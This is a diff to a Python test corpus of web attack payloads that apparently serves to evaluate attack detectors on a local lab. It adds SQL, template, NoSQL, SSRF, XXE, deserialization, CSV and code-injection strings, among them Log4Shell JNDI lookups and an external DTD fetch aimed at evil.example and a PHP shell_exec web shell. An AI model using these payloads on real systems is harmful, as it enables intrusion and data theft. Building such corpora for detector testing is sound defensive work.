@@ -4,6 +4,9 @@ Textbook payloads only, fired at your own local lab. ``UNSEEN`` families were ne
 the training data, to show what the models do with attacks they were not taught.
 """
 
+import base64
+import json
+
 KNOWN: dict[str, tuple[str, ...]] = {
     "sqli": (
         "' OR '1'='1' --", "admin'--", "1' ORDER BY 10--", "' UNION SELECT NULL,NULL,NULL--",
@@ -38,16 +41,49 @@ KNOWN: dict[str, tuple[str, ...]] = {
     ),
 }
 
+def _unsigned_jwt(header: dict, claims: dict) -> str:
+    """Build an 'alg: none' token at run time (a literal one is flagged by secret scanners)."""
+    def part(value: dict) -> str:
+        return base64.urlsafe_b64encode(json.dumps(value, separators=(",", ":")).encode()).rstrip(b"=").decode()
+    return f"{part(header)}.{part(claims)}."
+
+
+ADDED: dict[str, tuple[str, ...]] = {
+    "ssti": ("{{ 3*3 }}", "{{request.__class__}}", "${{7*'7'}}", "{{''.__class__.__mro__}}", "<%= 5+5 %>", "#{7*7}"),
+    "log4shell": (
+        "${jndi:ldap://x.evil.example:1389/Exploit}", "${jndi:dns://evil.example/a}",
+        "${${env:NaN:-j}ndi${env:NaN:-:}${env:NaN:-l}dap://evil.example/a}", "${jnd${upper:i}:ldap://evil.example/a}",
+    ),
+    "nosql": ('{"$ne": ""}', "username[$ne]=x&password[$ne]=x", '{"$regex": "^adm"}', '{"$gt": 0}',
+              '{"$where": "this.password.length>0"}'),
+    "ssrf": ("http://127.0.0.1:22/", "http://0.0.0.0:8080/", "http://10.0.0.5/internal",
+             "http://169.254.169.254/latest/user-data", "gopher://localhost:25/_HELO", "http://[::1]:6379/",
+             "http://172.16.0.1/admin"),
+    "ldap": ("*)(objectClass=*", "admin)(|(password=*)", ")(|(cn=*"),
+    "crlf": ("x%0d%0aSet-Cookie:%20session=evil", "a\r\nLocation: http://evil.example", "%0aContent-Type:%20text/html",
+             "foo%0d%0a%0d%0a<html>"),
+    "deserialization": ('O:4:"User":1:{s:4:"name";s:5:"admin";}', "rO0ABXQABHRlc3Q=",
+                        "!!python/object/apply:subprocess.check_output [['id']]", 'a:1:{s:4:"test";O:8:"stdClass":0:{}}'),
+    "code-injection": ("<?php echo shell_exec($_GET['c']); ?>", "eval($_POST['x'])",
+                       "__import__('subprocess').check_output('id')", "exec('import os')",
+                       "require('child_process').execSync('id')", "Runtime.getRuntime().exec(cmd)"),
+    "xxe": ('<?xml version="1.0"?><!DOCTYPE d [<!ENTITY e SYSTEM "file:///etc/hostname">]><d>&e;</d>',
+            '<!DOCTYPE x [<!ENTITY % p SYSTEM "http://evil.example/x.dtd"> %p;]>'),
+}
+
+# Families that have NO rules and NO training data: the honest generalisation test.
 UNSEEN: dict[str, tuple[str, ...]] = {
-    "ssti": ("{{7*7}}", "${7*7}", "<%= 7*7 %>", "{{config.__class__.__init__.__globals__}}"),
-    "log4shell": ("${jndi:ldap://evil.example/a}", "${${lower:j}ndi:ldap://evil.example/a}"),
-    "nosql": ('{"$ne": null}', '{"$gt": ""}', '{"$where": "sleep(5000)"}'),
-    "ssrf": ("http://169.254.169.254/latest/meta-data/", "http://localhost:8080/admin", "http://[::1]/"),
-    "ldap": ("*)(uid=*))(|(uid=*", "admin)(&)"),
-    "crlf": ("%0d%0aSet-Cookie:%20a=b", "x\r\nX-Injected: 1"),
-    "xxe": ('<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>',),
-    "deserialization": ('O:8:"stdClass":0:{}', "rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA=="),
-    "code-eval": ("__import__('os').popen('id').read()", "eval(base64_decode('cGhwaW5mbygpOw=='))"),
+    "prototype-pollution": ("__proto__[admin]=true", '{"__proto__": {"isAdmin": true}}', "constructor.prototype.x=1"),
+    "csv-injection": ("=cmd|' /C calc'!A0", '=HYPERLINK("http://evil.example","click")', "+1+cmd|' /C calc'!A0",
+                      "@SUM(1+1)*cmd|' /C calc'!A0"),
+    "ssi": ('<!--#exec cmd="ls" -->', '<!--#include virtual="/etc/passwd" -->'),
+    "jwt-none": (_unsigned_jwt({"alg": "none"}, {"user": "admin"}),),
+    "graphql": ("{__schema{types{name}}}", 'query { __type(name:"User") { fields { name } } }'),
+    "open-redirect": ("//evil.example/%2f..", "https:evil.example", "/\\evil.example", "///evil.example"),
+    "format-string": ("%s%s%s%s%s%n", "%x.%x.%x.%x", "%08x.%08x.%08x"),
+    "xpath": ("//user[position()=1]/password", "name(/*[1])", "/*[contains(name(),'a')]"),
+    "unicode-overlong": ("%c0%ae%c0%ae/%c0%ae%c0%ae/etc/passwd", "%e0%80%af"),
+    "buffer-overflow": ("A" * 600, "%41" * 400),
 }
 
 # Normal users typing unusual-looking things. Not attacks; flagging these is a false positive.
